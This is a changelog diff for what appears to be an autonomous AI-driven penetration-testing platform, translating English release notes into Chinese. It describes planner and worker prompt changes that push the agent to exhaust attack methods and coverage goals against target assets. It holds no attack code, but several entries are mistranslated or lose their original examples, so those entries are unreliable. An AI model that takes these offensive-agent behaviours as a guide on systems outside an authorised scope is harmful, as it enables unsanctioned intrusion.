+- 将norma升级为v0.3.4：MCP工具输出获得截断和磁盘溢出（请参阅`651b961`）；后来的 v0.3.6 支持就地挂钟总结。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
@@ -1146,61 +1146,61 @@ First release of this fork. The engine underneath is still upstream's, but this 
 
 ### LLM
 
-#### Added
+#### 已添加
 
-- Model configurations gain an "output limit", plus a choice of which request field name carries it: the limit caps how many tokens a single reply may generate and is sent with every request; 0 (default) = do not send the field, the server's default decides. It is not the same as the "context window" — the latter is the model's total capacity, used only locally to compute compression thresholds, and never appears in requests. The field-name switch only matters for the `openai` (Chat Completions) format: empty (default) sends `max_tokens`, which the vast majority of compatible gateways only accept; OpenAI's official reasoning models (o-series / GPT-5), conversely, only accept `max_completion_tokens` and respond to `max_tokens` with `unsupported_parameter`, so such endpoints must be switched manually. The other two formats hardcode their field names (Anthropic is `max_tokens`, Responses API is `max_output_tokens`), so for non-openai formats the switch is greyed out and cleared on save. Also connected a link that was never wired before: none of planner / worker / chat / main agent / goal decomposition ever set an output limit — openai-style never sent it, Anthropic fell back to the SDK's 8192 — so adding the config without wiring this link would make any filled number ineffective; now the value is resolved per round from the configuration, just like "streaming output", and takes effect the round after a failover switch. Behavior is completely unchanged after upgrading existing databases (new column defaults to 0 and empty field name).
-- Clicking "Test" in the backend now logs each HTTP attempt's status code and the gateway's raw response body to the server log (bodies truncated to 4K), making it easier to diagnose 401s, quota messages, empty frames, HTML page responses, etc., instead of only seeing the UI's collapsed ok / err. This logging does not depend on the "LLM records" toggle.
+- 模型配置获得“输出限制”，以及选择哪个请求字段名称携带它：该限制限制了单个回复可以生成并随每个请求发送的令牌数量； 0（默认）= 不发送该字段，由服务器的默认值决定。它与“上下文窗口”不同——后者是模型的总容量，仅在本地用于计算压缩阈值，并且从不出现在请求中。字段名称开关仅对 `openai`（聊天完成）格式重要：空（默认）发送 `max_tokens`，绝大多数兼容网关仅接受；相反，OpenAI 的官方推理模型（o-series / GPT-5）仅接受 `max_completion_tokens` 并用 `unsupported_parameter` 响应 `max_tokens`，因此必须手动切换此类端点。其他两种格式硬编码其字段名称（Anthropic 为 `max_tokens`，Responses API 为 `max_output_tokens`），因此对于非 openai 格式，开关显示为灰色并在保存时清除。还连接了一个以前从未连接过的链接：规划器/工作人员/聊天/主代理/目标分解都没有设置输出限制——openai风格从未发送过它，Anthropic回落到SDK的8192——因此在不连接此链接的情况下添加配置将使任何填充的数字无效；现在，该值每轮都会从配置中解析，就像“流输出”一样，并在故障转移切换后的轮次中生效。升级现有数据库后，行为完全不变（新列默认为 0 且字段名称为空）。
+- 现在，单击后端中的“测试”会将每个 HTTP 尝试的状态代码和网关的原始响应正文记录到服务器日志中（正文被截断为 4K），从而更容易诊断 401、配额消息、空帧、HTML 页面响应等，而不仅仅是看到 UI 折叠的 ok/err。此日志记录不依赖于“LLM 记录”切换。
 
-#### Changed
+#### 改变了
 
-- The task LLM configuration chain can now be modified in any state, no longer restricted to "Running / Paused / chain exhausted": after a task ends (done / failed / timeout), the main agent conversation still uses this chain, and when a model on the chain had problems you previously could neither edit it nor continue interacting. Both terminal-state blocks — the backend HTTP layer and the DB transaction layer — were removed, and the frontend dialog allows editing and saving for terminal tasks too. Saving a terminal task no longer reopens quota-blocked intents (those intents are moved to open — no worker executes them, and they no longer meet the "rerun intent" conditions); to keep running, use rerun intent / add goal, which pull the task back to the running state.
+- 任务LLM配置链现在可以在任何状态下修改，不再局限于“运行/暂停/链耗尽”：任务结束（完成/失败/超时）后，主代理对话仍然使用该链，当链上的模型出现问题时，您之前既无法编辑它也无法继续交互。两个终端状态块——后端 HTTP 层和数据库事务层——都被删除，前端对话框也允许编辑和保存终端任务。保存终端任务不再重新打开配额阻止的意图（这些意图被移至打开状态 - 没有工作人员执行它们，并且它们不再满足“重新运行意图”条件）；要继续运行，请使用重新运行意图/添加目标，这会将任务拉回运行状态。
 
-### Agent
+### 代理
 
-#### Changed
+#### 改变了
 
-- "Messaging a running Worker to adjust its direction" now reuses the existing pause / resume + transcript resume mechanism, behaving consistently with main agent conversations: it previously used a self-built intervention persistence protocol that touched scheduling barriers, recovery flows, and a dozen-plus activity query filters. Now messages are injected via the next round's input, and the intent runs directly in a dedicated goroutine, unconstrained by the 3-slot worker pool — send and it runs; the frontend keeps the message box and restores the "Continue directly" button, with sending now carried over SSE. No DB schema changes. Trade-offs: messages live only in memory with no crash recovery, and the task may transiently exceed concurrency by one worker while messaging (a low-frequency scenario, acceptable).
+- “向正在运行的 Worker 发送消息以调整其方向”现在重用了现有的暂停/恢复 + 转录恢复机制，其行为与主代理对话一致：它之前使用了自建的干预持久性协议，该协议触及了调度障碍、恢复流程和十几个活动查询过滤器。现在，消息通过下一轮的输入注入，并且意图直接在专用 goroutine 中运行，不受 3 槽工作池的限制 — 发送并运行；前端保留消息框并恢复“直接继续”按钮，现在通过 SSE 进行发送。没有数据库架构更改。权衡：消息仅存在于内存中，没有崩溃恢复，并且在消息传递时任务可能会暂时超过一个工作人员的并发数（低频场景，可接受）。
 
-### Tasks
+### 任务
 
-#### Fixed
+#### 固定
 
-- Fixed out-of-memory (OOM) crashes when archiving large tasks: archiving now streams the snapshot instead of reading the whole task into memory at once; also closed three recovery gaps on the cold-archive path — traffic from modern installs lives only in SQLite, and previously a crash between the PostgreSQL commit and the SQLite commit would leave an archived task's traffic stranded in hot storage with no way to recover; now a staging journal is written whether or not a history directory exists, and a missing `journal.json` is treated as discardable.
-- Fixed system sluggishness with many tasks: loading conversations and loading pages had noticeable delays. Queries for the task list, task context, and exploration records were optimized together, and the frontend dashboard, conversation page, and task details page reduced duplicate requests in sync.
+- 修复了归档大型任务时内存不足 (OOM) 崩溃的问题：归档现在会流式传输快照，而不是立即将整个任务读入内存；还弥补了冷归档路径上的三个恢复差距——来自现代安装的流量仅存在于 SQLite 中，而以前 PostgreSQL 提交和 SQLite 提交之间的崩溃将使已归档任务的流量滞留在热存储中而无法恢复；现在，无论历史目录是否存在，都会写入临时日志，并且丢失的 `journal.json` 被视为可丢弃。
+- 修复了许多任务的系统缓慢问题：加载对话和加载页面有明显的延迟。任务列表、任务上下文和探索记录的查询一起优化，前端仪表板、对话页面和任务详细信息页面同步减少重复请求。
 
-### Assets
+### 资产
 
-#### Changed
+#### 改变了
 
-- Removed the "at most 256 rules" limit on company asset scopes: companies entering scopes IP by IP / domain by domain easily hit this cap, after which they could only split into multiple companies, even though the scope itself is no slower with more entries. The cap was removed in all three places — frontend, backend, and demo mock; each rule is still limited to 1024 characters, and the 2 MiB request body cap remains as a backstop (roughly forty to fifty thousand rules).
+- 删除了对公司资产范围的“最多 256 条规则”限制：逐个 IP/逐个域进入范围的公司很容易达到此上限，之后它们只能拆分为多个公司，尽管范围本身并没有随着条目的增加而变慢。所有三个地方的上限都被取消了——前端、后端和演示模拟；每条规则仍然限制为 1024 个字符，并且 2 MiB 请求正文上限仍然作为后备（大约四十到五万条规则）。
 
-### Skills
+### 技能
 
-#### Fixed
+#### 固定
 
-- Fixed "upload failed: zip: unsupported compression" when uploading skill archives: the Go standard library only ships Store / Deflate decompressors, so bzip2 and Zstandard archives written by compression software at non-default settings could not be opened at all. Both decompressors are now added (pure Go implementations, no new external dependencies); methods that genuinely cannot be decompressed, like Deflate64 / LZMA / XZ / PPMd, and encrypted archives, now produce a clear message before extraction naming exactly which file uses which compression method and how to repackage it, instead of throwing the low-level English error at the user.
-- Fixed skill-internal filename validation rejecting Chinese filenames as illegal: path validation used to be an ASCII whitelist of `[A-Za-z0-9-_./]`, so an archive with even one Chinese-named file (like `reference/notes.md`) failed the whole upload with "archive contains illegal paths". Now it's a Unicode blacklist: filenames in any language and spaces are allowed, while control characters, invalid UTF-8, zero-width and bidi control characters (RLO filename spoofing), `\ % # ? * : " < > |`, and `..` / absolute paths / empty path segments are still rejected — directory traversal protection is unchanged. Skill names are likewise relaxed — ASCII is still limited to lowercase letters, digits, and hyphens (the agentskills.io spec), while non-ASCII letters like Chinese can be used directly as skill names, but spaces, dots, and path separators are not accepted.
-- Fixed garbled filenames or whole-package rejection when extracting Chinese-language archives made by Windows compression software: such zips do not set the UTF-8 flag and write filenames as GBK; they are now decoded with a GBK fallback before path validation. Also, quoted frontmatter like `name: "My Skill"` now correctly yields the skill name.
+- 修复了上传技能档案时出现“上传失败：zip：不支持的压缩”的问题：Go 标准库仅附带 Store / Deflate 解压器，因此非默认设置下压缩软件编写的 bzip2 和 Zstandard 档案根本无法打开。现在添加了两个解压缩器（纯 Go 实现，没有新的外部依赖项）；真正无法解压缩的方法，如 Deflate64 / LZMA / XZ / PPMd 和加密档案，现在会在提取之前生成一条清晰的消息，准确命名哪个文件使用哪种压缩方法以及如何重新打包它，而不是向用户抛出低级英语错误。
+- 修复了技能内部文件名验证拒绝中文文件名非法的问题：路径验证曾经是 `[A-Za-z0-9-_./]` 的 ASCII 白名单，因此即使包含一个中文名称文件（如 `reference/notes.md`）的存档也会导致整个上传失败，并显示“存档包含非法路径”。现在它是一个 Unicode 黑名单：允许任何语言和空格的文件名，而控制字符、无效的 UTF-8、零宽度和双向控制字符（RLO 文件名欺骗）、`\ % # ? * : " < > |` 和 `..` / 绝对路径 / 空路径段仍然被拒绝 - 目录遍历保护不变。技能名称同样放宽 - ASCII 仍然限于小写字母、数字和连字符（agentkills.io 规范），而非 ASCII 字母（如中文）可以直接用作技能名称，但不接受空格、点和路径分隔符。
+- 修复了提取 Windows 压缩软件制作的中文压缩包时文件名乱码或整个包被拒绝的问题：此类 zip 不会设置 UTF-8 标志并将文件名写入 GBK；现在，它们在路径验证之前使用 GBK 回退进行解码。此外，像 `name: "My Skill"` 这样引用的 frontmatter 现在可以正确生成技能名称。
 
-### UI
+### 用户界面
 
-#### Added
+#### 已添加
 
-- The findings page gains an "All findings" flat view, set as default, switching with the original "Group by task" view via header tabs: the grouped view requires expanding tasks one by one to see vulnerabilities, which is a detour when you just want to scan a cross-task list. The flat view is one big cross-task table (10/20/50/100 per page) with behavior identical to the grouped view — checkbox export, inline expand for evidence and detailed reports, inline edit of name/category/severity, change handling status, deep-dive, delete. Both views share the stat cards and filter bar; switching does not lose filters, and the current view plus filters are stored locally; polling only hits the current view, inline edits write both caches, so switching never shows stale data.
-- The findings page gains a "By asset" view: an asset tree on the left (company → root domain / IP → subdomain → service → endpoint; the company level only appears when assets actually have an owner), and on the right the findings under the selected node's entire subtree, sharing the same table and the same filters as the other two views. The tree only includes assets with findings, with ancestor chains filled in as needed (when a finding hangs only on the deepest endpoint, the layers above are still assembled); node counts are subtree aggregates deduplicated by finding; findings whose assets were deleted or were never linked go into the "Unlinked assets" bucket. Unlike the other two views, the asset view does not poll — it queries on entering the view, changing filters, adding/removing/editing findings in the page, or clicking the tree's refresh button; the left tree is a navigation structure, no need to recompute every 5 seconds. Each tree level shows only the delta relative to the level above (subdomains drop the root domain suffix, services show `https :443`, endpoints show only the path); full values are in hover tooltips and breadcrumbs; when there are too many nodes, whole levels drop the endpoint/service tiers with a notice, and counts still roll up.
+- 结果页面获得默认设置的“所有结果”平面视图，通过标题选项卡与原始“按任务分组”视图切换：分组视图需要逐个展开任务才能查看漏洞，当您只想扫描跨任务列表时，这是一种绕道。平面视图是一个大型跨任务表（每页 10/20/50/100），其行为与分组视图相同 — 复选框导出、内联展开证据和详细报告、内联编辑 name/category/severity、更改处理状态、深入研究、删除。两个视图共享统计卡和过滤栏；切换不会丢失滤镜，当前视图加滤镜后保存在本地；轮询仅命中当前视图，内联编辑写入两个缓存，因此切换永远不会显示过时的数据。
+- 结果页面获得“按资产”视图：左侧的资产树（公司 → 根域/IP → 子域 → 服务 → 端点；仅当资产实际有所有者时才会显示公司级别），右侧是所选节点的整个子树下的结果，与其他两个视图共享相同的表和相同的过滤器。该树仅包含具有发现的资产，并根据需要填充祖先链（当发现仅挂在最深的端点时，上面的层仍然组装）；节点计数是通过查找去重的子树聚合；其资产已被删除或从未链接的结果将进入“未链接的资产”存储桶。与其他两个视图不同，资产视图不会轮询 - 它会在进入视图、更改过滤器、页面中的 adding/removing/editing 结果或单击树的刷新按钮时进行查询；左边的树是一个导航结构，不需要每5秒重新计算一次。每个树级别仅显示相对于上一级的增量（子域删除根域后缀，服务显示 `https :443`，端点仅显示路径）；完整值位于悬停工具提示和面包屑中；当节点太多时，整个级别会下降 endpoint/service 层并发出通知，并且计数仍然会累积。
 
-#### Fixed
+#### 固定
 
-- Fixed conversation records being squeezed and unreadable in session details on mobile: on narrow screens the session list collapses, yielding width to the records themselves.
+- 修复了移动设备上的会话详细信息中的对话记录被挤压且无法读取的问题：在窄屏幕上，会话列表会折叠，从而为记录本身提供宽度。
 
-### Dependencies
+### 依赖关系
 
-#### Changed
+#### 改变了
 
-- Upgraded norma v0.3.2 → v0.3.3: adds `Config.MaxTokensField`, letting OpenAI Chat Completions' output limit be sent as `max_completion_tokens` instead (reasoning models only accept this key). The two keys are mutually exclusive — only one is sent, default still `max_tokens`.
-- Upgraded `golang.org/x/mod` v0.37.0 → v0.40.0, fixing two dependency security alerts.
+- 升级的norma v0.3.2→v0.3.3：添加`Config.MaxTokensField`，让OpenAI聊天完成的输出限制以`max_completion_tokens`的形式发送（推理模型仅接受此密钥）。这两个密钥是互斥的——只发送一个，默认仍然是 `max_tokens`。
+- 升级了 `golang.org/x/mod` v0.37.0 → v0.40.0，修复了两个依赖项安全警报。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@neouks](https://github.com/neouks)
@@ -1210,30 +1210,30 @@ First release of this fork. The engine underneath is still upstream's, but this 
 
 ### LLM
 
-#### Fixed
+#### 固定
 
-- Fixed the "non-streaming" toggle reverting to "streaming" after saving and reopening (#69): the config list API's DTO was missing the `streaming` field, so the response never returned it, and the frontend read `undefined` and always fell back to the default streaming; the actual write and DB storage were fine — it just could not be read back. The DTO regained the field (without `omitempty`, so `false` must appear in the response too).
-- The connection test now verifies the model actually replies, and tests with the configuration's real send/receive mode (#65): previously it only checked whether HTTP succeeded, so a request that went through but got zero model reply (thinking burned the budget / content swallowed by safety policy / the compatibility layer dropping `content`) still reported "connection successful", which was inconsistent with the "no reply" behavior in conversations; and the test always used streaming, so a non-streaming configuration was actually testing a different channel. Now an empty reply is judged a failure outright, success shows the model's reply in the message, and the current streaming toggle is carried into the test, keeping "test passed" consistent with "conversations work".
+- 修复了保存并重新打开后“非流”切换恢复为“流”的问题 (#69)：配置列表 API 的 DTO 缺少 `streaming` 字段，因此响应从未返回它，前端读取 `undefined` 并始终回退到默认流；实际的写入和数据库存储都很好——只是无法读回。 DTO 重新获得了该字段（没有 `omitempty`，因此 `false` 也必须出现在响应中）。
+- 连接测试现在验证模型是否实际回复，并使用配置的真实 send/receive 模式（#65）进行测试：之前它只检查 HTTP 是否成功，因此请求通过但得到零模型回复（认为烧毁了预算/被安全策略吞没的内容/兼容性层丢弃了 `content`）仍然报告“连接成功”，这与对话中的“无回复”行为不一致；并且测试始终使用流式传输，因此非流式配置实际上是在测试不同的通道。现在，空回复将被直接判断为失败，成功会在消息中显示模型的回复，并将当前流切换带入测试，保持“测试通过”与“对话工作”一致。
 
-### Agent
+### 代理
 
-#### Changed
+#### 改变了
 
-- `list_facts` is now paginated + keyword-filtered, avoiding blowing up the context in one call when there are many facts (#74): returns the latest 20 by default, supports `limit` (cap 100) / `before` cursor / `q` summary keyword, and returns `{facts, total, has_more, next_before}`; overly long per-item summaries are truncated by character count (full text still via `node_detail`). The worker / planner prompts were synced to the pagination semantics. Existing databases get a one-time migration refreshing the new parameter schema into the tool catalog table (`SeedTool` inserts only on first insert, otherwise the tool management page shows "no parameters").
+- `list_facts`现在分页+关键字过滤，避免在有很多事实时在一次调用中炸毁上下文（#74）：默认返回最新20个，支持`limit`（上限100）/ `before`光标/ `q`摘要关键字，并返回`{facts, total, has_more, next_before}`；过长的每项摘要将按字符数截断（全文仍通过 `node_detail`）。工作人员/规划人员提示已同步到分页语义。现有数据库进行一次性迁移，将新参数模式刷新到工具目录表中（`SeedTool` 仅在第一次插入时插入，否则工具管理页面显示“无参数”）。
 
-### Tools
+### 工具
 
-#### Added
+#### 已添加
 
-- The "Tool executions" page gains tool call count statistics (#72): the toolbar's "Statistics" button opens a dialog showing per-tool call counts, shares, and failure counts (sorted by count descending); it reuses the list's task / keyword filters and computes over the whole result set, not the current page, fetching only when the dialog opens.
+- “工具执行”页面获取工具调用计数统计信息 (#72)：工具栏的“统计信息”按钮会打开一个对话框，显示每个工具的调用计数、份额和失败计数（按计数降序排序）；它重用列表的任务/关键字过滤器并计算整个结果集，而不是当前页面，仅在对话框打开时获取。
 
-### Dependencies
+### 依赖关系
 
-#### Changed
+#### 改变了
 
-- Upgraded norma v0.3.1 → v0.3.2: fixes silently dropped reasoning/refusal in OpenAI-family responses (Responses gains `reasoning_text`), dedup of the three reasoning field names, bounded retry of empty responses (zero content blocks), and gateway 400s caused by compression boundaries cutting tool pairings (also repairing existing orphans already baked into transcripts).
+- 升级的norma v0.3.1→v0.3.2：修复了OpenAI系列响应中默默删除的reasoning/refusal（响应获得`reasoning_text`），三个推理字段名称的重复数据删除，空响应的有界重试（零内容块）以及由压缩边界切割工具配对引起的网关400（还修复了已经烘焙到转录本中的现有孤儿）。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 
@@ -1241,286 +1241,286 @@ First release of this fork. The engine underneath is still upstream's, but this 
 
 ### LLM
 
-#### Added
+#### 已添加
 
-- Each LLM configuration supports a streaming/non-streaming toggle (default streaming): on means streaming SSE; off means true non-streaming (`stream:false`, one complete JSON returned at once), which can bypass some gateways' broken SSE implementations (empty frames, lost thinking-field frames), at the cost of losing realtime progress and realtime token counts during runs. worker / planner / mainagent / chat / goals all take the value dynamically from the currently active configuration; the three Provider wrappers `llmpool` / `llmrec` / task runtime all support non-streaming; `llm_profiles` gains a `streaming` column with an `ALTER` backfill for existing databases (default `true`, old configurations unaffected).
-- Support for LLM configurations in the OpenAI Responses API format: each configuration gains a third format `openai-responses` (hitting `POST /v1/responses`), alongside Chat Completions / Anthropic; `BaseURL` normalization, default model `gpt-5`; the `format` constraint of `llm_profiles` adds `openai-responses` with an idempotent migration for existing databases; the frontend format dropdown gains "OpenAI (Responses API)". Depends on the norma v0.3.1 upgrade (includes the `reasoning_content` pass-through fix).
-- Record the raw HTTP of LLM requests/responses: captures the real wire body at the HTTP transport layer, preserving tool schemas, `tool_use` blocks, and raw SSE frames invisible in the normalized view; each of norma's internal retry attempts is kept individually; `llm_records` gains `raw_request` / `raw_response` columns with an `ALTER` backfill for existing databases; the records page details panel gains a "Raw" view toggle and request/response copy buttons (with an `execCommand` fallback for insecure contexts).
+- 每个 LLM 配置都支持 streaming/non-streaming 切换（默认流式传输）： on 表示流式传输 SSE； off 表示真正的非流式传输（`stream:false`，一次返回一个完整的 JSON），它可以绕过某些网关的损坏的 SSE 实现（空帧、丢失思维域帧），但代价是在运行期间丢失实时进度和实时令牌计数。 worker/planner/mainagent/chat/goals 都从当前活动的配置中动态获取值；三个Provider包装器`llmpool` / `llmrec` /任务运行时都支持非流； `llm_profiles` 获得一个 `streaming` 列，其中包含现有数据库的 `ALTER` 回填（默认 `true`，旧配置不受影响）。
+- 支持 OpenAI 响应 API 格式的 LLM 配置：每个配置都会获得第三种格式 `openai-responses`（点击 `POST /v1/responses`），以及聊天完成/人性化； `BaseURL`归一化，默认模型`gpt-5`； `llm_profiles` 的 `format` 约束为 `openai-responses` 添加了现有数据库的幂等迁移；前端格式下拉菜单获得“OpenAI（响应 API）”。取决于norma v0.3.1升级（包括`reasoning_content`直通修复）。
+- 记录LLM requests/responses的原始HTTP：在HTTP传输层捕获真实的线体，保留在标准化视图中不可见的工具模式、`tool_use`块和原始SSE帧；每一次norma的内部重试尝试都是单独保存的； `llm_records` 获得 `raw_request` / `raw_response` 列，并对现有数据库进行 `ALTER` 回填；记录页面详细信息面板获得“原始”视图切换和 request/response 复制按钮（针对不安全的上下文提供 `execCommand` 后备）。
 
-### Conversations
+### 对话
 
-#### Changed
+#### 改变了
 
-- Session list multi-select becomes a "Multi-select" mode toggle: the list no longer permanently shows per-row checkboxes (cleaner look); the header becomes a "N total + Multi-select" button; clicking "Multi-select" enters selection mode (checkboxes, select all, batch delete), "Done" exits and clears the selection, and batch delete exits automatically when all succeed (stays in selection mode on failures for easy retry); single-item rename / pin / delete still go through the per-row ⋯ menu.
+- 会话列表多选变为“多选”模式切换：列表不再永久显示每行复选框（外观更清晰）；表头变成“N共+多选”按钮；点击“多选”进入选择模式（复选框、全选、批量删除），“完成”退出并清除选择，批量删除全部成功则自动退出（失败时保持选择模式，方便重试）；单项重命名/固定/删除仍然通过每行 ⋯ 菜单。
 
-### UI
+### 用户界面
 
-#### Changed
+#### 改变了
 
-- Enhanced task management, session operations, and traffic viewing experience (#57): task list column sort preferences are now persisted, inline rename is triggered directly by an icon (no longer via a menu), and drawer (sheet) interactions and traffic viewing details were polished.
+- 增强的任务管理、会话操作和流量查看体验 (#57)：现在保留任务列表列排序首选项，内联重命名直接由图标触发（不再通过菜单），抽屉（工作表）交互和流量查看细节得到了完善。
 
-#### Fixed
+#### 固定
 
-- Worker asset labels now show only domains and IPs, and empty-label cases are handled correctly.
+- 工作人员资产标签现在仅显示域和 IP，并且可以正确处理空标签情况。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- The planner's goal judgment gains a "quantitative acceptance check": when a goal contains quantifiable acceptance criteria (asset test coverage reaches X%, N flags obtained, a certain permission gained), the measured values in `graph_overview` (`coverage.pct`, findings count, etc.) must be checked before `prove_goal`; if the measured values fall short, `prove_goal` is forbidden and intents are dispatched to close the gap instead — it may not be marked met early on grounds of "the main part is done / roughly achieved". Fixed the problem where a goal requiring 100% coverage was judged complete at a measured 40%.
+- 规划者的目标判断获得“定量验收检查”：当目标包含可量化的验收标准时（资产测试覆盖率达到X%、获得N个标志、获得某种许可），必须在`prove_goal`之前检查`graph_overview`中的测量值（`coverage.pct`、结果计数等）；如果测量值达不到，则禁止 `prove_goal`，并发送意图来缩小差距 - 可能不会以“主要部分已完成/大致实现”为由提前标记为满足。修复了需要 100% 覆盖率的目标在测量到 40% 时被判定为完成的问题。
 
-#### Changed
+#### 改变了
 
-- Rewrote the criteria for "0 intents this round" in the planner prompt: the original text described 0 intents as "the most common, most important principle", which made the planner fold too early when goals were unmet and untested surface remained in scope. Now 0 intents should only be produced in two concrete situations — ① every direction thought of is already covered by open/running/recent_done intents; ② the next step depends on the output of a currently running work that has not appeared yet (wait for it to finish and plan on the next wake-up after the graph updates). A reverse constraint was added: when there genuinely are uncovered new directions independent of running works, or the goal is unmet with untested surface remaining, do not fold just because "0 intents is common".
-- Strengthened the "evidence bar for negative conclusions" in the worker prompt: for negative conclusions like "not injectable / port closed / no login entry" that could make the planner abandon an entire direction, reasonable methods within the intent must be exhausted before concluding (switch encoding/parameter/path/method); if methods are unfinished or evidence is weak, always mark `confidence=inferred`, avoiding welding a whole route shut with a rash `observed` negative (wrong negatives early in a task especially derail direction and are hard to self-heal).
-- The above planner / worker default prompt changes are appended as new versions and switched to current via one-time migrations (`reseedPlannerPrompt` / `reseedWorkerPrompt`, each guarded by a settings flag); old versions are kept in version history, and users who customized prompts can restore them from the version records.
+- 重写了规划器提示中“本轮 0 意图”的标准：原文将 0 意图描述为“最常见、最重要的原则”，这使得规划器在目标未实现且未测试的表面仍在范围内时过早折叠。现在 0 意图只能在两种具体情况下产生 - ① 所想到的每个方向都已经被 open/running/recent_done 意图覆盖； ② 下一步取决于当前正在运行的一个尚未出现的工作的输出（等待它完成并计划图形更新后的下一次唤醒）。添加了反向约束：当真正发现了独立于正在运行的作品的新方向时，或者由于剩余未经测试的表面而未达到目标时，不要仅仅因为“0意图很常见”而放弃。
+- 强化了工作提示中的“否定结论的证据栏”：对于“不可注入/端口关闭/无登录入口”等可能使规划者放弃整个方向的否定结论，必须用尽意图内的合理方法才能得出结论（切换encoding/parameter/path/method）；如果方法未完成或证据薄弱，请始终标记 `confidence=inferred`，避免用鲁莽的 `observed` 否定焊接整个路线（任务早期的错误否定，尤其是偏离方向，并且很难自我修复）。
+- 上述规划器/工作人员默认提示更改将作为新版本附加，并通过一次性迁移切换到当前版本（`reseedPlannerPrompt` / `reseedWorkerPrompt`，每个都由设置标志保护）；旧版本保留在版本历史中，自定义提示的用户可以从版本记录中恢复它们。
 
-### Operations
+### 运营
 
-#### Added
+#### 已添加
 
-- Added `reset-password.sh` to reset the admin (username fixed as `ARTEX`) password: supports both local / docker deployments; connection info can be specified explicitly or read automatically from `--dsn`/`$ARTEX_PG_DSN`/`config.json`; uses `pgcrypto` in the database to generate a bcrypt hash compatible with backend login and writes it back to `settings.auth.password_hash`, no service restart needed after reset. The password is passed via an environment variable, never enters the process argv, and is escaped against injection.
+- 新增`reset-password.sh`重置admin（用户名固定为`ARTEX`）密码：支持本地/docker部署；连接信息可以显式指定或从 `--dsn`/`$ARTEX_PG_DSN`/`config.json` 自动读取；使用数据库中的`pgcrypto`生成兼容后端登录的bcrypt哈希并写回`settings.auth.password_hash`，重置后无需重新启动服务。密码通过环境变量传递，永远不会进入进程 argv，并且会被转义以防止注入。
 
-### Contributors
+### 贡献者
 
 - [@Autumn-27](https://github.com/Autumn-27)
 - [@neouks](https://github.com/neouks)
 
 ## [0.3.4] - 2026-08-24
 
-### UI
+### 用户界面
 
-#### Added
+#### 已添加
 
-- After selecting multiple tasks in the task list you can batch-change their category; the target category supports "Uncategorized" to move tasks out of their current category; the whole batch writes in one transaction, and failures can only be tasks deleted after being selected.
+- 在任务列表中选择多个任务后，可以批量更改其类别；目标类别支持“未分类”，将任务移出当前类别；整批写在一个事务中，失败只能是选中后删除任务。
 
-#### Changed
+#### 改变了
 
-- The new-task "Task category" changed from a dropdown to a searchable input: typing filters existing categories, Enter (or clicking "Create" in the dropdown) instantly creates and selects a name not in the database, and the selection shows as a removable tag; still limited to a single category.
+- 新任务“任务类别”从下拉列表更改为可搜索输入：键入过滤现有类别，回车（或单击下拉列表中的“创建”）立即创建并选择数据库中没有的名称，并且选择显示为可移动标签；仍然局限于单一类别。
 
-### Conversations
+### 对话
 
-#### Fixed
+#### 固定
 
-- Fixed messages being blocked with "LLM not configured, cannot chat" when the conversation had an LLM configuration selected but no global active configuration existed. The pre-send check only looked at the global active configuration, while actual execution prefers the conversation-selected configuration — the two resolution logics were inconsistent; they are now unified into one (session/Agent binding first, global as fallback).
-- The cannot-chat message is now differentiated by state: no configuration at all suggests "Add a configuration", having configurations but none activated suggests "Activate one or specify one for this session" — no longer always showing "Not configured", making it easier to locate the problem.
+- 修复了当对话选择了 LLM 配置但不存在全局活动配置时，消息被阻止并显示“LLM 未配置，无法聊天”的问题。预发送检查只查看全局活动配置，而实际执行时更倾向于会话选择配置——两种解析逻辑不一致；它们现在统一为一个（首先是 session/Agent 绑定，全局作为后备）。
+- 无法聊天消息现在按状态区分：完全没有配置提示“添加配置”，有配置但未激活提示“为此会话激活一项或指定一项”——不再总是显示“未配置”，更容易定位问题。
 
-### Agent
+### 代理
 
-#### Added
+#### 已添加
 
-- For tasks whose goals are all met, intents dispatched by the main agent via `add_intent` can be claimed and executed by Workers directly, stopping when done: the Planner does not run in this state (a task with no open goals does not enter planning), avoiding it re-judging goal completion and cancelling freshly dispatched intents; once the frontier is drained the task returns to Completed. Before dispatching an intent, the main agent asks the user, based on the intent content, whether to register it as a formal goal — registering restores the task's normal autonomous planning.
+- 对于目标全部满足的任务，主代理通过 `add_intent` 派发的 Intent 可以直接被 Workers 认领并执行，完成后停止：Planner 不会在此状态下运行（没有开放目标的任务不进入计划），避免其重新判断目标完成情况并取消新派发的 Intent；一旦边界耗尽，任务将返回“已完成”。在发送意图之前，主代理会根据意图内容询问用户是否将其注册为正式目标——注册后将恢复任务正常的自主规划。
 
-#### Changed
+#### 改变了
 
-- When `step_ids` of `get_worker_trace` / `get_task_worker_trace` exceed the per-call cap (5), it no longer errors outright — it returns the full content of the first 5 steps and tells you via `returned_step_ids` / `omitted_step_ids` / `notice` which were fetched and which remain, with a hint that "if this is enough, no further fetch is needed". Duplicate and invalid ids in the input are deduplicated and removed before counting.
+- 当 `get_worker_trace` / `get_task_worker_trace` 的 `step_ids` 超过每次调用上限 (5) 时，它不再直接出错 - 它返回前 5 个步骤的完整内容，并通过 `returned_step_ids` / `omitted_step_ids` / `notice` 告诉您哪些已获取，哪些剩余，并提示“如果这足够了，则不需要进一步获取”。输入中的重复和无效 ID 在计数之前会进行重复数据删除和删除。
 
-#### Fixed
+#### 固定
 
-- The task list now sorts by task id descending (newest first), replacing the previous sort by creation time. Multiple tasks created in the same instant had identical timestamps and unstable ordering, which — combined with 10-second polling and random map iteration — made them frequently swap positions in the list.
+- 任务列表现在按任务 ID 降序排序（最新的在前），取代了以前按创建时间排序。在同一时刻创建的多个任务具有相同的时间戳和不稳定的排序，再加上 10 秒轮询和随机映射迭代，使得它们频繁地交换列表中的位置。
 
-### Assets
+### 资产
 
-#### Fixed
+#### 固定
 
-- Fixed company attribution recomputation being broken by a single row of dirty data: when `assets.ip` held a hostname (written by an agent or the asset API), `a.ip::inet` threw `22P02`, making add/edit of company asset scopes and company deletion all fail and roll back. Switched to the safe conversion `try_inet()` — illegal values are skipped instead of aborting the whole statement.
-- Unparseable `ip` values are no longer silently skipped: after saving a company scope, it explicitly reports how many assets' `ip` is not a legal IP (with concrete ids and values), reminding that these assets will not be attributed by IP/CIDR rules; the same information is written to the server log, covering paths with no frontend response (company deletion, scopesentry sync, agent writes).
